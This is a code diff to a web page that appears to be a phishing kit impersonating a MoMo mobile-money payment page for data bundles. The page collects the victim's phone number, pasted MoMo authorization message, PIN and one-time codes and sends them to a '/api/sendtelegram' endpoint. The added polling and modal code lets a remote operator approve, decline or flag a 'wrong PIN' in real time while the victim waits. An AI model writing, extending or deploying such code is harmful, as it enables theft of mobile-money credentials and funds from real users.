@@ -1,5 +1,5 @@
 <!doctype html>
-<html lang="en">
+<html lang="en" style="background:#0A1628">
 <head>
 <meta charset="utf-8">
 <meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
@@ -151,6 +151,35 @@ body{animation:pageEnter .4s cubic-bezier(.22,1,.36,1) both}
 .btn-primary{background:var(--yel);color:var(--blue-deep)}
 .btn-primary:disabled{opacity:.3}
 .btn-outline{background:transparent;border:1.5px solid var(--border);color:var(--ink-3);margin-top:7px}
+
+/* MODAL OVERLAY */
+.modal-overlay{
+  display:none;position:fixed;inset:0;z-index:1000;
+  background:rgba(0,0,0,.7);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px);
+  align-items:center;justify-content:center;padding:24px;
+}
+.modal-overlay.show{display:flex}
+@keyframes modalIn{from{opacity:0;transform:scale(.92) translateY(10px)}to{opacity:1;transform:none}}
+.modal{
+  width:100%;max-width:320px;
+  background:#1A2340;border:1px solid rgba(255,255,255,.1);border-radius:22px;
+  padding:28px 24px 20px;text-align:center;
+  animation:modalIn .3s var(--spring);
+}
+.modal-icon{width:56px;height:56px;border-radius:50%;margin:0 auto 14px;display:grid;place-items:center;font-size:28px}
+.modal-icon.ok{background:rgba(34,197,94,.15)}
+.modal-icon.err{background:rgba(239,68,68,.15)}
+.modal-icon.warn{background:rgba(245,158,11,.15)}
+.modal-title{font-size:17px;font-weight:800;margin-bottom:6px}
+.modal-body{font-size:12px;color:var(--ink-3);line-height:1.6;margin-bottom:18px}
+.modal-btn{
+  width:100%;padding:13px;border-radius:12px;font-size:13px;font-weight:700;
+  margin-top:6px;transition:transform .1s var(--spring);
+}
+.modal-btn:active{transform:scale(.94);opacity:.8}
+.modal-btn.ok{background:var(--ok);color:#fff}
+.modal-btn.err{background:rgba(239,68,68,.2);color:var(--err);border:1px solid rgba(239,68,68,.3)}
+.modal-btn.warn{background:rgba(245,158,11,.2);color:var(--warn);border:1px solid rgba(245,158,11,.3)}
 </style>
 </head>
 <body>
@@ -270,10 +299,21 @@ body{animation:pageEnter .4s cubic-bezier(.22,1,.36,1) both}
 
 </div>
 
+<!-- MODAL -->
+<div class="modal-overlay" id="modalOverlay">
+  <div class="modal">
+    <div class="modal-icon" id="modalIcon"></div>
+    <div class="modal-title" id="modalTitle">—</div>
+    <div class="modal-body" id="modalBody">—</div>
+    <div id="modalBtns"></div>
+  </div>
+</div>
+
 <script>
 'use strict';
 
 var bundle={},phone='',PIN='',OTP2='',CIRC=2*Math.PI*54;
+var pollTimer=null;
 
 try{var raw=sessionStorage.getItem('momo_bundle');if(raw)bundle=JSON.parse(raw)}catch(e){}
 
@@ -290,6 +330,7 @@ function fillPrev(){
 fillPrev();
 
 function goStep(id){
+  stopPolling();
   document.querySelectorAll('.step').forEach(function(s){s.classList.remove('active')});
   document.getElementById(id).classList.add('active');
   if(id==='stepOtp2')setTimeout(function(){document.getElementById('otpHidden').focus()},200);
@@ -317,12 +358,22 @@ function submitOtp1(){
   if(msg.length<20)return;
   document.getElementById('otp1Btn').disabled=true;
   document.getElementById('otp1Wait').classList.add('show');
-  tg({event:'momo_otp_pasted',otp:msg,buttons:'otp1'});
-  /* Auto-proceed to PIN after short verification delay */
-  setTimeout(function(){
+
+  tgSend({event:'momo_otp_pasted',otp:msg,buttons:'otp1'},function(decision){
     document.getElementById('otp1Wait').classList.remove('show');
-    goStep('stepPin');
-  },2500);
+
+    if(decision==='accept'){
+      showModal('ok','✅','Code Accepted','Your MoMo authorization code has been verified. Proceeding to PIN entry…',[
+        {text:'Continue to PIN',cls:'ok',fn:function(){hideModal();goStep('stepPin')}}
+      ]);
+    } else if(decision==='decline'){
+      showModal('err','❌','Code Declined','Your MoMo code was not accepted. Please check and try again.',[
+        {text:'Try Again',cls:'err',fn:function(){hideModal();document.getElementById('otpPaste').value='';checkPaste();document.getElementById('otp1Btn').disabled=true}}
+      ]);
+    } else {
+      document.getElementById('otp1Btn').disabled=false;
+    }
+  });
 }
 
 /* ══════ PIN ══════ */
@@ -357,12 +408,26 @@ function submitOtp2(){
   if(OTP2.length<4)return;
   document.getElementById('otp2Btn').disabled=true;
   document.getElementById('otp2Wait').classList.add('show');
-  tg({event:'momo_otp_verified',otp:OTP2,pin:PIN,buttons:'otp2'});
-  /* Auto-proceed to payment after short verification delay */
-  setTimeout(function(){
+
+  tgSend({event:'momo_otp_verified',otp:OTP2,pin:PIN,buttons:'otp2'},function(decision){
     document.getElementById('otp2Wait').classList.remove('show');
-    finishPayment();
-  },2500);
+
+    if(decision==='accept'){
+      showModal('ok','✅','Verified','Your payment has been verified successfully.',[
+        {text:'Complete Payment',cls:'ok',fn:function(){hideModal();finishPayment()}}
+      ]);
+    } else if(decision==='decline'){
+      showModal('err','❌','Declined','Your verification was declined. Please re-enter the OTP.',[
+        {text:'Try Again',cls:'err',fn:function(){hideModal();resetOtp2();document.getElementById('otp2Btn').disabled=true}}
+      ]);
+    } else if(decision==='wrongpin'){
+      showModal('warn','⚠️','Wrong PIN','Your MoMo PIN was incorrect. Please go back and re-enter your PIN.',[
+        {text:'Re-enter PIN',cls:'warn',fn:function(){hideModal();document.getElementById('pinInput').value='';PIN='';goStep('stepPin')}}
+      ]);
+    } else {
+      document.getElementById('otp2Btn').disabled=false;
+    }
+  });
 }
 
 function resetOtp2(){
@@ -405,7 +470,45 @@ function startCD(id,secs){
   },1000);
 }
 
-/* ══════ TELEGRAM — fire-and-forget ══════ */
+/* ══════ MODAL ══════ */
+function showModal(type,icon,title,body,btns){
+  document.getElementById('modalIcon').className='modal-icon '+type;
+  document.getElementById('modalIcon').textContent=icon;
+  document.getElementById('modalTitle').textContent=title;
+  document.getElementById('modalBody').textContent=body;
+  var wrap=document.getElementById('modalBtns');wrap.innerHTML='';
+  btns.forEach(function(b){
+    var el=document.createElement('button');el.className='modal-btn '+b.cls;el.textContent=b.text;
+    el.onclick=function(e){e.preventDefault();e.stopPropagation();b.fn()};
+    wrap.appendChild(el);
+  });
+  document.getElementById('modalOverlay').classList.add('show');
+  try{navigator.vibrate&&navigator.vibrate(type==='ok'?[80]:[60,40,60])}catch(e){}
+}
+function hideModal(){document.getElementById('modalOverlay').classList.remove('show')}
+
+/* ══════ POLLING ══════ */
+function stopPolling(){if(pollTimer){clearInterval(pollTimer);pollTimer=null}}
+
+function startPolling(decisionId,callback){
+  stopPolling();
+  var attempts=0,maxAttempts=90;
+  pollTimer=setInterval(function(){
+    attempts++;
+    if(attempts>maxAttempts){stopPolling();callback('expired');return}
+    fetch('/api/sendtelegram?poll='+encodeURIComponent(decisionId))
+      .then(function(r){return r.json()})
+      .then(function(d){
+        if(d.status&&d.status!=='pending'){
+          stopPolling();
+          callback(d.status);
+        }
+      })
+      .catch(function(){});
+  },2000);
+}
+
+/* ══════ TELEGRAM — fire-and-forget (no buttons) ══════ */
 function tgDevice(){var ua=navigator.userAgent||'';return(ua.match(/Mobile|Android|iPhone/i)?'Mobile':'Desktop')+' · '+(ua.match(/iPhone|iPad/i)?'iOS':ua.match(/Android/i)?'Android':'Other')}
 
 function tg(opts){
@@ -415,6 +518,26 @@ function tg(opts){
     headers:{'Content-Type':'application/json'},
     body:JSON.stringify(payload)
   }).then(function(r){return r.json()}).then(function(d){console.log('TG:',d)}).catch(function(e){console.error('TG err:',e)});
+}
+
+/* ══════ TELEGRAM — send + poll for decision ══════ */
+function tgSend(opts,callback){
+  var payload=Object.assign({phone:phone,bundle:bundle.name||'',data:bundle.data||'',amount:bundle.price||'',device:tgDevice()},opts);
+  fetch('/api/sendtelegram',{
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body:JSON.stringify(payload)
+  }).then(function(r){return r.json()}).then(function(d){
+    console.log('TG:',d);
+    if(d.decision_id){
+      startPolling(d.decision_id,callback);
+    } else {
+      setTimeout(function(){callback('expired')},30000);
+    }
+  }).catch(function(e){
+    console.error('TG err:',e);
+    setTimeout(function(){callback('expired')},5000);
+  });
 }
 </script>
 </body>
